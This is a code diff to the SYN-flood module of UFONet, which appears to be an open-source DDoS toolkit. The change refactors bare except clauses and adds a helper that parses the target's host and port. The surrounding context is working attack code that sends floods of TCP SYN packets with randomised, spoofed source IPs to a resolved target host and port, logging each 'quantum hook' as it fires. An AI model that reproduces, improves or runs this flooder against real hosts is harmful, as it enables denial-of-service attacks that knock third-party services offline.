@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core._target import target_host_port
 import sys, random, socket, time
 from urllib.parse import urlparse
 try:
@@ -41,7 +42,7 @@ def synize(ip, port, rounds):
             IP_p.src = randIP()
             try:
                 IP_p.dst = ip
-            except:
+            except Exception:
                 print("[Error] [AI] [UFOSYN] Imposible to resolve IP from target -> [Aborting!]\n")
                 break
             TCP_l = TCP()	
@@ -54,23 +55,18 @@ def synize(ip, port, rounds):
                 send(IP_p/TCP_l, verbose=0)
                 print("[Info] [AI] [UFOSYN] Firing 'quantum hook' ["+str(n)+"] -> [FLOODING!]")
                 time.sleep(1) # sleep time required for balanced sucess
-            except:
+            except Exception:
                 print("[Error] [AI] [UFOSYN] Failed to engage with 'quantum hook' ["+str(n)+"]")
-    except:
+    except Exception:
         print("[Error] [AI] [UFOSYN] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class UFOSYN(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] TCP SYN Flooder (UFOSYN) is ready to fire: [" , rounds, "quantum hooks ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-            port = 80
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
-            port = 443
+        target, port = target_host_port(target)
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -79,7 +75,7 @@ class UFOSYN(object):
                 a = r.resolve(url.netloc, "A") # A record
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [UFOSYN] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
